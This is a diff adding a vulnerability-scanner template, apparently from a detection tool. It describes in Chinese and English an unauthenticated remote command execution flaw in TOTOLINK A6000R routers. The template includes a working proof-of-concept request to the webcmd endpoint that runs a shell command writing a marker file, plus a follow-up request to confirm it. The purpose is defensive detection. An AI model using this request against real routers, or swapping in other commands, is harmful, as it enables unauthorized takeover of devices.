@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-totolink-webcmd-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: GET
+      Url: /cgi-bin/luci/admin/mtk/webcmd?cmd=echo%20ts7f3a9c2e8b1d4p6%20%3E/www/ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: webcmd 直接执行 cmd 参数，向 /www 写入只含固定标记的探测文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.txt
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取探测文件，验证命令确实被执行
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: TOTOLINK
+Tags:
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: TOTOLINK A6000R webcmd 未授权远程命令执行（取回验证）
+        Description: |
+            TOTOLINK A6000R 路由器 /cgi-bin/luci/admin/mtk/webcmd 接口未鉴权，cmd 参数直接作为
+            命令执行。
+            判定依据（两步取回验证）：第 1 步执行 echo ts7f3a9c2e8b1d4p6 > /www/ts7f3a9c2e8b1d4p6.txt
+            写探测文件，第 2 步 GET /ts7f3a9c2e8b1d4p6.txt；只有命令真的被执行、文件内容包含标记才
+            命中，误报率低。
+            已知边界：覆盖 A6000R 及使用相同 webcmd 模块的型号；探测文件为纯文本标记。
+        Solution: |
+            升级 TOTOLINK 固件；webcmd 调试接口默认关闭。
+        AffectedProducts: ""
+    en:
+        Name: TOTOLINK A6000R webcmd Unauthenticated RCE (Fetch-back Verify)
+        Description: |
+            The unauthenticated /cgi-bin/luci/admin/mtk/webcmd endpoint of TOTOLINK A6000R routers
+            executes the cmd parameter as a system command.
+            Detection (two-step fetch-back): step 1 runs `echo ts7f3a9c2e8b1d4p6 >
+            /www/ts7f3a9c2e8b1d4p6.txt`, step 2 GETs /ts7f3a9c2e8b1d4p6.txt; a hit requires the file to
+            exist with the marker inside.
+            Known limits: covers A6000R and models sharing the webcmd module; the probe is a harmless
+            text file.
+        Solution: |
+            Upgrade TOTOLINK firmware; keep the webcmd debug endpoint disabled.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
